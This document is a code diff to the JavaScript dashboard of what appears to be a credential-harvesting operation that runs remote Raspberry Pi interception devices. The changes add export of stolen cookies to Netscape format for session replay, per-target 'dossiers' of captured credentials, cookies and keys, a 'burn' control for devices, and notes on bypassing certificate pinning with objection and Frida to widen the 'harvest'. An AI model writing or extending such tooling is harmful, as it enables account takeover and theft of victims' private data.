@@ -1,3 +1,19 @@
+
+function cookiesToNetscape(cookieHeader, domain) {
+  // cookieHeader: "a=1; b=2"
+  const lines = ["# Netscape HTTP Cookie File"];
+  const parts = String(cookieHeader || "").split(";").map((s) => s.trim()).filter(Boolean);
+  for (const part of parts) {
+    const eq = part.indexOf("=");
+    if (eq < 0) continue;
+    const name = part.slice(0, eq).trim();
+    const val = part.slice(eq + 1).trim();
+    const d = domain || "";
+    lines.push([d, "TRUE", "/", "FALSE", "0", name, val].join("\t"));
+  }
+  return lines.join("\n");
+}
+
 const content = document.getElementById("content");
 const title = document.getElementById("view-title");
 const pollPill = document.getElementById("poll-pill");
@@ -59,6 +75,7 @@ async function renderPis() {
         <div class="actions">
           <button class="btn primary" data-copy="${esc(ssh)}">Copy SSH</button>
           <button class="btn" data-filter-pi="${esc(p.hostname)}">View harvest</button>
+          <button class="btn" data-burn="${esc(p.hostname)}" style="border-color:#7f1d1d;color:#fca5a5">Burn</button>
         </div>
       </div>`;
     })
@@ -70,6 +87,21 @@ async function renderPis() {
       toast("SSH command copied");
     });
   });
+  
+  content.querySelectorAll("[data-burn]").forEach((btn) => {
+    btn.addEventListener("click", async () => {
+      const host = btn.getAttribute("data-burn");
+      if (!confirm("Request burn for " + host + "?")) return;
+      try {
+        const r = await window.harvest.burn(host);
+        await window.harvest.copy(r.ssh_cmd || "");
+        toast("Burn recorded — SSH cmd copied");
+      } catch (e) {
+        toast(String(e.message || e));
+      }
+    });
+  });
+
   content.querySelectorAll("[data-filter-pi]").forEach((btn) => {
     btn.addEventListener("click", () => {
       view = "data";
@@ -96,6 +128,10 @@ async function renderData(preset = {}) {
       <input id="f-until" type="datetime-local">
       <button class="btn primary" id="f-go">Query</button>
       <button class="btn" id="f-cookies">Copy cookies JSON</button>
+      <button class="btn" id="f-netscape">Copy Netscape</button>
+      <input id="f-tid-dossier" placeholder="tid for dossier">
+      <button class="btn" id="f-dossier">Open dossier</button>
+      <select id="f-pri"><option value="">any priority</option><option value="40">≥40</option><option value="60">≥60</option><option value="80">≥80</option></select>
     </div>
     <div id="table-wrap"><div class="empty">Run a query</div></div>`;
 
@@ -113,6 +149,8 @@ async function renderData(preset = {}) {
     if (tid) params.tid = tid;
     if (type) params.type = type;
     if (q) params.q = q;
+    const pri = document.getElementById("f-pri") && document.getElementById("f-pri").value;
+    if (pri) params.min_priority = pri;
     if (since) params.since = new Date(since).getTime();
     if (until) params.until = new Date(until).getTime();
     params.limit = 300;
@@ -147,6 +185,33 @@ async function renderData(preset = {}) {
   };
 
   document.getElementById("f-go").onclick = run;
+  
+  document.getElementById("f-netscape").onclick = async () => {
+    const rows = (window.__lastRows || []).filter((r) => r.type === "cookies");
+    let out = "";
+    for (const r of rows) {
+      let d = r.data;
+      try { d = typeof d === "string" ? JSON.parse(d) : d; } catch (e) {}
+      const c = (d && d.cookie) || "";
+      out += cookiesToNetscape(c, r.site || "") + "\n";
+    }
+    await window.harvest.copy(out);
+    toast("Netscape cookies copied");
+  };
+  document.getElementById("f-dossier").onclick = async () => {
+    const tid = document.getElementById("f-tid-dossier").value.trim() || document.getElementById("f-tid").value.trim();
+    if (!tid) { toast("tid required"); return; }
+    try {
+      const d = await window.harvest.dossier(tid);
+      const wrap = document.getElementById("table-wrap");
+      wrap.innerHTML = `<div class="card"><h3>Dossier ${esc(tid)}</h3>
+        <div class="meta">sites: ${esc((d.sites||[]).join(", "))}</div>
+        <h4>Creds</h4><pre class="mono">${esc(JSON.stringify(d.creds,null,2))}</pre>
+        <h4>Cookies</h4><pre class="mono">${esc(JSON.stringify(d.cookies,null,2))}</pre>
+        <h4>Keys</h4><pre class="mono">${esc(JSON.stringify(d.keys,null,2))}</pre></div>`;
+    } catch (e) { toast(e.message); }
+  };
+
   document.getElementById("f-cookies").onclick = async () => {
     const rows = (window.__lastRows || []).filter((r) => r.type === "cookies");
     const jar = rows.map((r) => {
@@ -178,6 +243,21 @@ async function renderStats() {
   }
 }
 
+async function renderNotes() {
+  title.textContent = "Pinning notes";
+  content.innerHTML = `<div class="card" style="max-width:720px">
+    <h3>Certificate pinning (lab)</h3>
+    <pre class="mono" style="white-space:pre-wrap">Android (rooted/emulator):
+  objection -g &lt;package&gt; explore
+  android sslpinning disable
+
+Frida TrustManagerImpl bypass — lab only.
+iOS: jailbreak + SSL Kill Switch / Frida nsspinningbypass.
+
+Browser traffic after CA install is the reliable harvest path.
+Pinned native apps need device control.</pre></div>`;
+}
+
 async function renderSettings() {
   title.textContent = "Settings";
   const cfg = await window.harvest.getConfig();
@@ -203,6 +283,7 @@ async function route() {
   if (view === "pis") await renderPis();
   else if (view === "data") await renderData();
   else if (view === "stats") await renderStats();
+  else if (view === "notes") await renderNotes();
   else await renderSettings();
 }
 
